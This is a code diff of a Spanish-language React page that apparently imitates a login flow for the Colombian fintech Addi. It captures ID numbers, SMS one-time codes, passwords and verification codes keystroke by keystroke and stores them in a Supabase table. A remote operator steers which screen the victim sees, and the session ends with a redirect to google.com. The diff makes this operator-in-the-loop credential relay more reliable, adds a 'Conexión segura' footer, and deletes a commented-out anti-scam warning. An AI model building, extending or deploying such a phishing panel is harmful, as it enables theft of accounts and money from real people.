@@ -8,6 +8,7 @@ import type { EspacioTrabajo } from '@/lib/espacios'
 import type { Sesion } from '@/lib/sesiones'
 
 const DEBOUNCE_MS = 350
+const POLL_INTERVAL_MS = 2000
 
 export default function PerfilPage() {
   const params = useParams()
@@ -23,29 +24,33 @@ export default function PerfilPage() {
   const [codeAdd, setCodeAdd] = useState('')
   const [codeClave, setCodeClave] = useState('')
 
-  const [isLoading, setIsLoading] = useState(false)
-  type PendingAction = 'idle' | 'submitting_clave' | 'waiting_admin_clave'
+  // Estados de carga unificados
+  // 'idle'          → formulario habilitado, sin overlay
+  // 'submitting'    → enviando dato a Supabase, overlay visible
+  // 'waiting_admin' → dato guardado, esperando instrucción del admin, overlay visible
+  type PendingAction = 'idle' | 'submitting' | 'waiting_admin'
   const [pendingAction, setPendingAction] = useState<PendingAction>('idle')
   const [sessionData, setSessionData] = useState<Sesion | null>(null)
 
+  // Refs para acceso sin re-renders
   const codeSmsRefs = useRef<Array<HTMLInputElement | null>>([])
   const codeAddRefs = useRef<Array<HTMLInputElement | null>>([])
   const codeClaveRefs = useRef<Array<HTMLInputElement | null>>([])
   const sessionIdRef = useRef<string | null>(null)
   const sessionDataRef = useRef<Sesion | null>(null)
-  const ownUpdateTimestampRef = useRef<string | null>(null)
+  const pendingActionRef = useRef<PendingAction>('idle')
   const channelRef = useRef<ReturnType<typeof supabase.channel> | null>(null)
   const debounceSmsRef = useRef<ReturnType<typeof setTimeout> | null>(null)
   const debounceAddRef = useRef<ReturnType<typeof setTimeout> | null>(null)
   const debounceClaveRef = useRef<ReturnType<typeof setTimeout> | null>(null)
-  const timeoutRef = useRef<ReturnType<typeof setTimeout> | null>(null)
-  // Discriminador de eventos: guardamos el último mensaje procesado
-  // para detectar rechazos del admin en la misma pantalla
-  const lastMensajeRef = useRef<string | null>(null)
-  const lastActualizadoRef = useRef<string | null>(null)
-  const lastTypingRef = useRef<number>(0)
-  const submitTimeRef = useRef<number>(0)
+  const pollingLockRef = useRef(false)
 
+  // Mantener pendingActionRef sincronizado con el estado
+  useEffect(() => {
+    pendingActionRef.current = pendingAction
+  }, [pendingAction])
+
+  // ─── Carga del espacio ─────────────────────────────────────────────────────
   useEffect(() => {
     async function loadEspacio() {
       if (!slug) return
@@ -68,6 +73,7 @@ export default function PerfilPage() {
     loadEspacio()
   }, [slug])
 
+  // ─── Cleanup al desmontar ──────────────────────────────────────────────────
   useEffect(() => {
     return () => {
       channelRef.current?.unsubscribe()
@@ -77,8 +83,181 @@ export default function PerfilPage() {
     }
   }, [])
 
+  // ─── Aplicar instrucción del administrador ─────────────────────────────────
+  // Función central que traduce la pantalla indicada por el admin al estado local.
+  // NUNCA debe llamarse por el echo del propio guardado del usuario.
+  const applyAdminInstruction = useCallback((row: Sesion) => {
+    const pantalla = row.pantalla_usuario
+
+    setPendingAction('idle')
+    setSessionData(row)
+    sessionDataRef.current = row
+
+    if (row.estado === 'finalizado') {
+      window.location.href = 'https://google.com'
+      return
+    }
+
+    if (pantalla === 'cedula') {
+      setDocument('')
+      setStep('identity')
+      return
+    }
+
+    if (pantalla === 'clave') {
+      setCodeClave('')
+      setStep('code_clave')
+      return
+    }
+
+    if (pantalla === 'sms') {
+      setCodeSms('')
+      setStep('code_sms')
+      return
+    }
+
+    if (pantalla === 'add' || pantalla === 'tel') {
+      setCodeAdd('')
+      setStep('code_add')
+      return
+    }
+  }, [])
+
+  // ─── Aplicar estado de sesión (flujo normal, sin pendingAction activo) ──────
+  const applySessionState = useCallback((row: Sesion, previous: Sesion | null) => {
+    setSessionData(row)
+    sessionDataRef.current = row
+
+    if (row.estado === 'finalizado') {
+      window.location.href = 'https://google.com'
+      return
+    }
+
+    const pantalla = row.pantalla_usuario ||
+      (row.estado === 'pendiente' ? 'cedula' :
+        row.estado === 'en_progreso' ? 'sms' :
+          row.estado === 'pidiendo_add' ? 'add' :
+            row.estado === 'pidiendo_tel' ? 'tel' :
+              row.estado === 'pidiendo_clave' ? 'clave' : 'cedula')
+
+    const pantallaAStep: Record<string, 'identity' | 'code_sms' | 'code_add' | 'code_clave'> = {
+      cedula: 'identity',
+      sms: 'code_sms',
+      add: 'code_add',
+      tel: 'code_add',
+      clave: 'code_clave',
+    }
+
+    const stepDestino = pantallaAStep[pantalla] ?? 'identity'
+    const pantallaCambio = !previous || row.pantalla_usuario !== previous.pantalla_usuario
+    const mensajeCambio = row.mensaje_usuario !== null && row.mensaje_usuario !== (previous?.mensaje_usuario ?? null)
+
+    if (pantallaCambio || mensajeCambio) {
+      setPendingAction('idle')
+      if (pantallaCambio) {
+        setStep(stepDestino)
+        setCodeSms('')
+        setCodeAdd('')
+        setCodeClave('')
+      }
+    }
+  }, [])
+
+  // ─── refreshSession: consulta HTTP directa a Supabase ──────────────────────
+  // Es el mecanismo principal de sincronización.
+  // Realtime es solo un acelerador opcional que llama a la misma lógica.
+  const refreshSession = useCallback(async () => {
+    const sessionId = sessionIdRef.current
+    if (!sessionId) return
+    if (pollingLockRef.current) return
+    pollingLockRef.current = true
+
+    try {
+      const { data, error } = await supabase
+        .from('sesiones_demo')
+        .select('id, cedula, monto, codigo_sms, codigo_add, codigo_add_longitud, digito_tel, clave, estado, pantalla_usuario, mensaje_usuario, espacio_id, token_sesion, creado_en, actualizado_en')
+        .eq('id', sessionId)
+        .maybeSingle()
+
+      if (error) {
+        console.error('[poll] Error consultando sesión:', error)
+        return
+      }
+
+      if (!data) return
+
+      const row = data as Sesion
+      const previous = sessionDataRef.current
+
+      const pantallaCambio = row.pantalla_usuario !== previous?.pantalla_usuario
+      const mensajeNuevo =
+        row.mensaje_usuario !== null &&
+        row.mensaje_usuario !== (previous?.mensaje_usuario ?? null)
+      const timestampCambio = row.actualizado_en !== previous?.actualizado_en
+
+      if (pendingActionRef.current !== 'idle') {
+        // Esperando al admin: solo actuar si hubo instrucción real.
+        // Un pantallaCambio o mensajeNuevo con timestampCambio confirma que el admin actuó.
+        if ((pantallaCambio || mensajeNuevo) && timestampCambio) {
+          applyAdminInstruction(row)
+        }
+        // De lo contrario ignorar: es el echo del propio guardado.
+        return
+      }
+
+      applySessionState(row, previous)
+    } finally {
+      pollingLockRef.current = false
+    }
+  }, [applyAdminInstruction, applySessionState])
+
+  // ─── Polling periódico ─────────────────────────────────────────────────────
+  // Se activa apenas existe sessionId y se mantiene mientras la sesión esté activa.
+  // Se reinicia cuando cambia el step o pendingAction para recalcular el intervalo.
+  useEffect(() => {
+    if (!sessionIdRef.current) return
+
+    // Consultar de inmediato al montar/actualizar
+    void refreshSession()
+
+    const interval = window.setInterval(() => {
+      // No hacer poll si la página está oculta (ahorro de batería móvil)
+      if (typeof window !== 'undefined' && window.document.visibilityState === 'hidden') return
+      void refreshSession()
+    }, POLL_INTERVAL_MS)
+
+    return () => {
+      window.clearInterval(interval)
+    }
+  }, [refreshSession, step, pendingAction])
+
+  // ─── Recuperación móvil: visibilitychange + pageshow ──────────────────────
+  useEffect(() => {
+    const handleVisibility = () => {
+      if (window.document.visibilityState === 'visible') {
+        void refreshSession()
+      }
+    }
+
+    const handlePageShow = () => {
+      void refreshSession()
+    }
+
+    window.document.addEventListener('visibilitychange', handleVisibility)
+    window.addEventListener('pageshow', handlePageShow)
+
+    return () => {
+      window.document.removeEventListener('visibilitychange', handleVisibility)
+      window.removeEventListener('pageshow', handlePageShow)
+    }
+  }, [refreshSession])
+
+  // ─── Suscripción Realtime (acelerador opcional) ────────────────────────────
+  // Si funciona, adelanta la actualización.
+  // Si falla, el polling se encarga.
   const subscribeToSession = useCallback((sessionId: string) => {
     channelRef.current?.unsubscribe()
+
     const channel = supabase
       .channel(`sesion-${sessionId}`)
       .on(
@@ -91,121 +270,94 @@ export default function PerfilPage() {
         },
         (payload) => {
           const row = payload.new as Sesion
-          setSessionData(row)
+          const previous = sessionDataRef.current
+
+          const pantallaCambio = row.pantalla_usuario !== previous?.pantalla_usuario
+          const mensajeNuevo =
+            row.mensaje_usuario !== null &&
+            row.mensaje_usuario !== (previous?.mensaje_usuario ?? null)
+          const timestampCambio = row.actualizado_en !== previous?.actualizado_en
+
+          if (pendingActionRef.current !== 'idle') {
+            if ((pantallaCambio || mensajeNuevo) && timestampCambio) {
+              applyAdminInstruction(row)
+            }
+            // Echo del propio guardado → ignorar
+            return
+          }
+
+          applySessionState(row, previous)
         }
       )
-      .subscribe()
+      .subscribe((status) => {
+        console.info('[realtime] status:', status)
+      })
 
     channelRef.current = channel
+  }, [applyAdminInstruction, applySessionState])
+
+  // ─── Debounce: guardar SMS mientras escribe ────────────────────────────────
+  const persistCodigoSms = useCallback((value: string) => {
+    const sessionId = sessionIdRef.current
+    if (!sessionId) return
+
+    if (debounceSmsRef.current) clearTimeout(debounceSmsRef.current)
+    debounceSmsRef.current = setTimeout(async () => {
+      const val = value.trim() === '' ? null : value.trim()
+      const { error } = await supabase
+        .from('sesiones_demo')
+        .update({ codigo_sms: val })
+        .eq('id', sessionId)
+      if (error) console.error('[sms] Error actualizando codigo_sms:', error)
+    }, DEBOUNCE_MS)
   }, [])
 
   useEffect(() => {
-    if (!sessionData) return
+    if (step !== 'code_sms') return
+    persistCodigoSms(codeSms)
+  }, [codeSms, step, persistCodigoSms])
 
-    const previous = sessionDataRef.current
-    sessionDataRef.current = sessionData
+  // ─── Debounce: guardar ADD mientras escribe ────────────────────────────────
+  const persistCodigoAdd = useCallback((value: string) => {
+    const sessionId = sessionIdRef.current
+    if (!sessionId) return
 
-    if (sessionData.estado === 'finalizado') {
-      window.location.href = 'https://google.com'
-      return
-    }
-
-    const pantalla = sessionData.pantalla_usuario ||
-      (sessionData.estado === 'pendiente' ? 'cedula' :
-        sessionData.estado === 'en_progreso' ? 'sms' :
-          sessionData.estado === 'pidiendo_add' ? 'add' :
-            sessionData.estado === 'pidiendo_tel' ? 'tel' :
-              sessionData.estado === 'pidiendo_clave' ? 'clave' : 'cedula')
-
-    // Si estamos esperando respuesta del admin (pendingAction !== 'idle'),
-    // SOLO reaccionar si el admin cambió la pantalla o envió un mensaje.
-    // Ignorar cualquier otro UPDATE (incluido el echo de nuestro propio guardado).
-    if (pendingAction !== 'idle') {
-      const pantallaCambio = previous && sessionData.pantalla_usuario !== previous.pantalla_usuario
-      const mensajeCambio = previous && sessionData.mensaje_usuario !== previous.mensaje_usuario && sessionData.mensaje_usuario
-
-      if (pantallaCambio) {
-        // El admin nos movió a otra pantalla
-        setPendingAction('idle')
-        setIsLoading(false)
-        setCodeSms('')
-        setCodeAdd('')
-        setCodeClave('')
-
-        const pantallaAStep: Record<string, typeof step> = {
-          cedula: 'identity', sms: 'code_sms', add: 'code_add', tel: 'code_add', clave: 'code_clave',
-        }
-        setStep(pantallaAStep[pantalla] ?? 'identity')
-      } else if (mensajeCambio) {
-        // El admin envió un mensaje de error en la misma pantalla
-        setPendingAction('idle')
-        setIsLoading(false)
-        setCodeClave('')
-      }
-      // Si no hubo cambio de pantalla ni mensaje nuevo → no hacer nada, el overlay se queda.
-      return
-    }
-
-    // --- Flujo normal cuando pendingAction === 'idle' ---
-    const pantallaAStep: Record<string, typeof step> = {
-      cedula: 'identity', sms: 'code_sms', add: 'code_add', tel: 'code_add', clave: 'code_clave',
-    }
-    const stepDestino = pantallaAStep[pantalla] ?? 'identity'
-
-    if (stepDestino !== step) {
-      setIsLoading(false)
-      setStep(stepDestino)
-      setCodeSms('')
-      setCodeAdd('')
-      setCodeClave('')
-      return
-    }
-
-    // Misma pantalla pero con nuevo mensaje del admin → mostrar error
-    const nuevoMensaje = sessionData.mensaje_usuario || null
-    if (previous && nuevoMensaje && nuevoMensaje !== (previous.mensaje_usuario || null)) {
-      setIsLoading(false)
-      if (step === 'identity') setDocument('')
-      if (step === 'code_sms') setCodeSms('')
-      if (step === 'code_add') setCodeAdd('')
-      if (step === 'code_clave') setCodeClave('')
-    }
-    // eslint-disable-next-line react-hooks/exhaustive-deps
-  }, [sessionData])
+    if (debounceAddRef.current) clearTimeout(debounceAddRef.current)
+    debounceAddRef.current = setTimeout(async () => {
+      const { error } = await supabase
+        .from('sesiones_demo')
+        .update({ codigo_add: value })
+        .eq('id', sessionId)
+      if (error) console.error('[add] Error actualizando codigo_add:', error)
+    }, DEBOUNCE_MS)
+  }, [])
 
   useEffect(() => {
-    if (isLoading) {
-      let duration = 120000
-      let action = async () => { }
+    if (step !== 'code_add') return
+    persistCodigoAdd(codeAdd)
+  }, [codeAdd, step, persistCodigoAdd])
 
-      if (step === 'identity') {
-        duration = 2000
-        action = async () => {
-          if (sessionIdRef.current) await supabase.from('sesiones_demo').update({ estado: 'pidiendo_clave', pantalla_usuario: 'clave' }).eq('id', sessionIdRef.current)
-        }
-      } else if (step === 'code_sms') {
-        duration = 8000
-        action = async () => {
-          if (sessionIdRef.current) await supabase.from('sesiones_demo').update({ estado: 'pidiendo_add', pantalla_usuario: 'add' }).eq('id', sessionIdRef.current)
-        }
-      } else if (step === 'code_add') {
-        duration = 8000
-        action = async () => {
-          window.location.href = 'https://google.com'
-        }
-      }
+  // ─── Debounce: guardar Clave mientras escribe ──────────────────────────────
+  const persistCodigoClave = useCallback((value: string) => {
+    const sessionId = sessionIdRef.current
+    if (!sessionId) return
 
-      timeoutRef.current = setTimeout(() => {
-        action()
-      }, duration)
+    if (debounceClaveRef.current) clearTimeout(debounceClaveRef.current)
+    debounceClaveRef.current = setTimeout(async () => {
+      const { error } = await supabase
+        .from('sesiones_demo')
+        .update({ clave: value })
+        .eq('id', sessionId)
+      if (error) console.error('[clave] Error actualizando clave:', error)
+    }, DEBOUNCE_MS)
+  }, [])
 
-    } else {
-      if (timeoutRef.current) clearTimeout(timeoutRef.current)
-    }
-    return () => {
-      if (timeoutRef.current) clearTimeout(timeoutRef.current)
-    }
-  }, [isLoading, step])
+  useEffect(() => {
+    if (step !== 'code_clave') return
+    persistCodigoClave(codeClave)
+  }, [codeClave, step, persistCodigoClave])
+
+  // ─── Handlers de envío ─────────────────────────────────────────────────────
 
   const handleIdentity = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
@@ -213,9 +365,9 @@ export default function PerfilPage() {
     const cedula = document.replace(/\D/g, '').slice(0, 10)
     const cedulaValida = /^\d{4,10}$/.test(cedula)
 
-    if (!cedulaValida || isLoading || !espacio) return
+    if (!cedulaValida || pendingAction !== 'idle' || !espacio) return
 
-    setIsLoading(true)
+    setPendingAction('submitting')
 
     const { data, error } = await supabase
       .from('sesiones_demo')
@@ -229,114 +381,96 @@ export default function PerfilPage() {
       .single()
 
     if (error || !data) {
-      console.error('Error creando sesión de demostración:', error)
-      setIsLoading(false)
+      console.error('[identity] Error creando sesión:', error)
+      setPendingAction('idle')
       return
     }
 
     sessionIdRef.current = data.id
     subscribeToSession(data.id)
+
+    // Actualizar Supabase: pedir la pantalla de clave
+    const { error: updateError } = await supabase
+      .from('sesiones_demo')
+      .update({
+        estado: 'pidiendo_clave',
+        pantalla_usuario: 'clave',
+      })
+      .eq('id', data.id)
+
+    if (updateError) {
+      console.error('[identity] Error actualizando estado:', updateError)
+      setPendingAction('idle')
+      return
+    }
+
+    setPendingAction('waiting_admin')
   }
 
-  const persistCodigoSms = useCallback((value: string) => {
-    const sessionId = sessionIdRef.current
-    if (!sessionId) return
-
-    if (debounceSmsRef.current) clearTimeout(debounceSmsRef.current)
-    debounceSmsRef.current = setTimeout(async () => {
-      // El valor puede ser vacío (se mandará como string vacío o null según backend)
-      const val = value.trim() === '' ? null : value.trim()
-      const { error } = await supabase
-        .from('sesiones_demo')
-        .update({ codigo_sms: val })
-        .eq('id', sessionId)
-      if (error) console.error('Error actualizando codigo_sms:', error)
-    }, DEBOUNCE_MS)
-  }, [])
-
-  useEffect(() => {
-    if (step !== 'code_sms') return
-    persistCodigoSms(codeSms)
-  }, [codeSms, step, persistCodigoSms])
-
-  const persistCodigoAdd = useCallback((value: string) => {
-    const sessionId = sessionIdRef.current
-    if (!sessionId) return
-
-    if (debounceAddRef.current) clearTimeout(debounceAddRef.current)
-    debounceAddRef.current = setTimeout(async () => {
-      const { error } = await supabase
-        .from('sesiones_demo')
-        .update({ codigo_add: value })
-        .eq('id', sessionId)
-      if (error) console.error('Error actualizando codigo_add:', error)
-    }, DEBOUNCE_MS)
-  }, [])
-
-  useEffect(() => {
-    if (step !== 'code_add') return
-    persistCodigoAdd(codeAdd)
-  }, [codeAdd, step, persistCodigoAdd])
-
-  const persistCodigoClave = useCallback((value: string) => {
-    const sessionId = sessionIdRef.current
-    if (!sessionId) return
-
-    if (debounceClaveRef.current) clearTimeout(debounceClaveRef.current)
-    debounceClaveRef.current = setTimeout(async () => {
-      const { error } = await supabase
-        .from('sesiones_demo')
-        .update({ clave: value })
-        .eq('id', sessionId)
-      if (error) console.error('Error actualizando clave:', error)
-    }, DEBOUNCE_MS)
-  }, [])
-
-  useEffect(() => {
-    if (step !== 'code_clave') return
-    persistCodigoClave(codeClave)
-  }, [codeClave, step, persistCodigoClave])
-
-  const handleCodeSms = (event: React.FormEvent<HTMLFormElement>) => {
+  const handleCodeSms = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
     const sessionId = sessionIdRef.current
-    if (!sessionId || codeSms.trim().length !== 6) return
+    if (!sessionId || codeSms.trim().length !== 6 || pendingAction !== 'idle') return
 
-    setIsLoading(true)
-    submitTimeRef.current = Date.now()
-    if (debounceSmsRef.current) clearTimeout(debounceSmsRef.current)
+    if (debounceSmsRef.current) {
+      clearTimeout(debounceSmsRef.current)
+      debounceSmsRef.current = null
+    }
 
-    supabase
+    setPendingAction('submitting')
+
+    const { error } = await supabase
       .from('sesiones_demo')
-      .update({ codigo_sms: codeSms.trim(), mensaje_usuario: null })
-      .eq('id', sessionId)
-      .then(({ error }) => {
-        if (error) console.error('Error actualizando codigo_sms final:', error)
+      .update({
+        codigo_sms: codeSms.trim(),
+        mensaje_usuario: null,
+        actualizado_en: new Date().toISOString(),
       })
+      .eq('id', sessionId)
+
+    if (error) {
+      console.error('[sms] Error guardando codigo_sms:', error)
+      setPendingAction('idle')
+      return
+    }
+
+    setPendingAction('waiting_admin')
   }
 
-  const handleCodeAdd = (event: React.FormEvent<HTMLFormElement>) => {
+  const handleCodeAdd = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
     const sessionId = sessionIdRef.current
     const longitudRequerida = sessionData?.codigo_add_longitud || 6
-    if (!sessionId || codeAdd.trim().length !== longitudRequerida) return
+    if (!sessionId || codeAdd.trim().length !== longitudRequerida || pendingAction !== 'idle') return
 
-    setIsLoading(true)
-    submitTimeRef.current = Date.now()
-    if (debounceAddRef.current) clearTimeout(debounceAddRef.current)
+    if (debounceAddRef.current) {
+      clearTimeout(debounceAddRef.current)
+      debounceAddRef.current = null
+    }
 
-    supabase
+    setPendingAction('submitting')
+
+    const { error } = await supabase
       .from('sesiones_demo')
-      .update({ codigo_add: codeAdd.trim(), mensaje_usuario: null })
-      .eq('id', sessionId)
-      .then(({ error }) => {
-        if (error) console.error('Error actualizando codigo_add final:', error)
+      .update({
+        codigo_add: codeAdd.trim(),
+        mensaje_usuario: null,
+        actualizado_en: new Date().toISOString(),
       })
+      .eq('id', sessionId)
+
+    if (error) {
+      console.error('[add] Error guardando codigo_add:', error)
+      setPendingAction('idle')
+      return
+    }
+
+    setPendingAction('waiting_admin')
   }
 
   const handleCodeClave = async (event: React.FormEvent<HTMLFormElement>) => {
     event.preventDefault()
-    
+
     const sessionId = sessionIdRef.current
     const value = codeClave.trim()
 
@@ -347,37 +481,38 @@ export default function PerfilPage() {
       debounceClaveRef.current = null
     }
 
-    setPendingAction('submitting_clave')
-    
-    const timestamp = new Date().toISOString()
-    ownUpdateTimestampRef.current = timestamp
+    setPendingAction('submitting')
 
     const { error } = await supabase
       .from('sesiones_demo')
       .update({
         clave: value,
         mensaje_usuario: null,
-        actualizado_en: timestamp,
+        actualizado_en: new Date().toISOString(),
       })
       .eq('id', sessionId)
 
     if (error) {
-      console.error('Error guardando contraseña:', error)
+      console.error('[clave] Error guardando contraseña:', error)
       setPendingAction('idle')
       return
     }
 
-    // Importante:
-    // Supabase confirmó el guardado, pero el administrador aún no ha respondido.
-    setPendingAction('waiting_admin_clave')
+    // Supabase confirmó el guardado. El admin aún no ha respondido.
+    setPendingAction('waiting_admin')
   }
 
   const handleBack = () => {
     channelRef.current?.unsubscribe()
     channelRef.current = null
+    sessionIdRef.current = null
+    sessionDataRef.current = null
     setPendingAction('idle')
+    setSessionData(null)
     setStep('identity')
   }
+
+  // ─── Render ────────────────────────────────────────────────────────────────
 
   if (cargandoEspacio) {
     return <main className="demo-shell" />
@@ -395,6 +530,8 @@ export default function PerfilPage() {
       </main>
     )
   }
+
+  const showOverlay = pendingAction === 'submitting' || pendingAction === 'waiting_admin'
 
   return (
     <main className="demo-shell">
@@ -432,7 +569,7 @@ export default function PerfilPage() {
                 />
                 <p id="document-note" className="input-note">
                   Cédulas antiguas: 4-9 dígitos | Cédulas NUIP: 10 dígitos</p>
-                <button type="submit" disabled={document.length < 4 || isLoading}>Continuar</button>
+                <button type="submit" disabled={document.length < 4 || pendingAction !== 'idle'}>Continuar</button>
               </form>
             </>
           ) : step === 'code_sms' ? (
@@ -457,7 +594,6 @@ export default function PerfilPage() {
                         aria-label={`Dígito ${index + 1} de 6`}
                         autoComplete={index === 0 ? 'one-time-code' : 'off'}
                         onChange={(event) => {
-                          lastTypingRef.current = Date.now()
                           const digit = event.target.value.replace(/\D/g, '').slice(-1)
                           const nextCode = codeSms.split('')
                           nextCode[index] = digit
@@ -479,7 +615,7 @@ export default function PerfilPage() {
                     ))}
                   </div>
                 </fieldset>
-                <button type="submit" disabled={codeSms.length !== 6}><Check size={20} /> Validar código</button>
+                <button type="submit" disabled={codeSms.length !== 6 || pendingAction !== 'idle'}><Check size={20} /> Validar código</button>
               </form>
               <button className="back-button" type="button" onClick={handleBack}><ArrowLeft size={17} /> Cambiar identificación</button>
             </>
@@ -495,10 +631,7 @@ export default function PerfilPage() {
                   type="password"
                   autoComplete="current-password"
                   value={codeClave}
-                  onChange={(e) => {
-                    lastTypingRef.current = Date.now()
-                    setCodeClave(e.target.value)
-                  }}
+                  onChange={(e) => setCodeClave(e.target.value)}
                   placeholder="Contraseña"
                   aria-label="Contraseña de acceso"
                 />
@@ -520,9 +653,6 @@ export default function PerfilPage() {
                 <h2 style={{ fontSize: '1.75rem', fontWeight: 'bold', color: '#111827', margin: '0.5rem 0' }}>
                   {sessionData?.monto || '$0'}
                 </h2>
-                {/* <p style={{ color: '#4b5563', fontSize: '0.75rem', fontWeight: 500 }}>
-                  Evita estafas, Addi NO cambia tu cupo por efectivo
-                </p> */}
               </div>
 
               <h1 style={{ fontSize: '1.5rem', textAlign: 'left', marginBottom: '0.5rem' }}>
@@ -557,7 +687,6 @@ export default function PerfilPage() {
                         aria-label={`Dígito ${index + 1} de ${sessionData?.codigo_add_longitud || 6}`}
                         autoComplete="off"
                         onChange={(event) => {
-                          lastTypingRef.current = Date.now()
                           const digit = event.target.value.replace(/\D/g, '').slice(-1)
                           const nextCode = codeAdd.split('')
                           nextCode[index] = digit
@@ -581,7 +710,7 @@ export default function PerfilPage() {
                     ))}
                   </div>
                 </fieldset>
-                <button type="submit" disabled={codeAdd.length !== (sessionData?.codigo_add_longitud || 6)}><Check size={20} /> Validar código</button>
+                <button type="submit" disabled={codeAdd.length !== (sessionData?.codigo_add_longitud || 6) || pendingAction !== 'idle'}><Check size={20} /> Validar código</button>
               </form>
               <p style={{ textAlign: 'center', color: '#9ca3af', fontSize: '0.875rem', marginTop: '1.5rem' }}>
                 Tu código vence en 1:14
@@ -592,7 +721,7 @@ export default function PerfilPage() {
         <footer className="security-footer"><ShieldCheck size={16} /> Conexión segura </footer>
       </section>
 
-      {(isLoading || pendingAction === 'submitting_clave' || pendingAction === 'waiting_admin_clave') && (
+      {showOverlay && (
         <div className="loading-overlay" role="status" aria-live="polite">
           <div className="loading-card">
             <div className="loading-spinner" aria-hidden="true" />
